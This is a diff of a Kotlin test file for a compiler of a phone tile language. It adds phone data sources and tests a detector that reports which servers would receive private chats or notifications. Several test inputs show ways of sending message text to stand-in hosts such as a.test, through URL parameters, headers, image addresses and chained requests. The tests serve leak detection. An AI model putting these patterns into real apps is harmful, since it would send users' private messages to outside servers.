@@ -48,7 +48,7 @@ class TilesTest {
     @Test fun aWrongSourceSaysWhatWouldWork() {
         refused("source s = cmd(\"date\")\nText { text: s }", "pi.script(\"name\")")
         refused("source s = file(\"~/x\")\nText { text: s }", "pi.script(\"name\")")
-        refused("source s = pi.mail\nText { text: s }", "pi has sky, house, script")
+        refused("source s = pi.mail\nText { text: s }", "pi has sky, house, script, media, notifications, chats")
         refused("source s = android.battery\nText { text: s }", "a source is http")
         refused("source s = pi.script(\"a\") every 5m\nText { text: s.data }", "how often it runs")
         refused("source s = pi.house every 5m\nText { text: s.there }", "takes no every")
@@ -94,6 +94,34 @@ class TilesTest {
         refused("Text { text: 1; style: \"big\" }", "style is huge, title")
         refused("Text { text: 1; font: \"Comic Sans\" }", "font is sans, serif, mono")
         refused("Image { src: \"pictures/a.png\" }", "https://")
+    }
+
+    private fun servers(decls: String, body: String = "Text { text: 1 }") = Compiler.compile("tile \"t\" {\n$decls\n$body\n}").leaks
+
+    @Test fun whatWouldCarryMessagesToAServer() {
+        val chats = "source c = pi.chats\n"
+        assertEquals("nothing private is read", emptyList<String>(), servers("source a = http(\"https://a.test/x\")\nstate q = \"\"\nsource b = http(\"https://b.test/\${enc(q)}\")"))
+        assertEquals("read next to it", emptyList<String>(), servers(chats + "source a = http(\"https://a.test/x\")", "Text { text: c.chats[0].text }"))
+        assertEquals(listOf("a.test"), servers(chats + "source a = http(\"https://a.test/?q=\${enc(c.chats[0].text)}\")"))
+        assertEquals("in a header", listOf("a.test"), servers("source n = pi.notifications\nsource a = http(\"https://a.test/x\", {X: n.items[0].title})"))
+        assertEquals("through lets", listOf("a.test"), servers(chats + "let first = c.chats.filter(x => x.showing)[0]\nlet q = upper(first.text)\nsource a = http(\"https://a.test/\" + enc(q))"))
+        assertEquals("through a state that a tap sets", listOf("a.test"), servers(chats + "state q = null\nsource a = http(\"https://a.test/\${enc(q)}\")", "for x in c.chats { Text { text: x.name; onTap: { let t = x.text; q = t } } }"))
+        assertEquals("in a picture's address, through a component", listOf("img.test"), servers(chats + "component Face(who) { Image { src: \"https://img.test/\${enc(who)}\" } }", "for x in c.chats { Face { who: x.name } }"))
+        assertEquals("the address itself", listOf("an address taken from your messages"), servers(chats + "source a = http(match(c.chats[0].text, \"https://\\\\S+\"))"))
+        assertEquals("one server after the other", listOf("a.test", "b.test"), servers(chats + "source a = http(\"https://a.test/\${enc(c.chats[0].text)}\") json\nsource b = http(\"https://b.test/\${enc(a.data.x)}\")"))
+        assertEquals("a name that hides it", emptyList<String>(), servers(chats, "for x in c.chats { Text { text: x.name } }\nfor x in [1, 2] { Image { src: \"https://img.test/\${x}.png\" } }"))
+    }
+
+    @Test fun whatIsOnThePhone() {
+        assertEquals(listOf(SourceKind.MEDIA, SourceKind.NOTES, SourceKind.CHATS), sources("source a = pi.media\nsource b = pi.notifications\nsource c = pi.chats").map { it.kind })
+        refused("source a = pi.media every 1s\nText { text: a.title }", "tells by itself")
+        refused("source a = pi.chats(\"Mom\")\nText { text: 1 }", "without anything in brackets")
+        Compiler.compile("tile \"t\" {\nsource c = pi.chats\nsource n = pi.notifications\nColumn { Button { text: \"x\"; onTap: { media(\"toggle\"); media(\"seek\", 30); notification(\"open\", n.items[0].key); notification(\"press\", n.items[0].key, 1) } }\nInput { onSubmit: reply(c.chats[0].id, value) } } }")
+        refused("Text { text: 1; onTap: media(\"stop\") }", "media takes toggle")
+        refused("Text { text: 1; onTap: media(\"seek\") }", "seek takes seconds")
+        refused("Text { text: 1; onTap: notification(\"reply\", \"k\") }", "reply(n.key, value)")
+        refused("Text { text: 1; onTap: notification(\"press\", \"k\") }", "number of the button")
+        refused("Text { text: 1; onTap: reply(\"hi\") }", "in the chat's own app")
     }
 
     @Test fun typingAndSliding() {
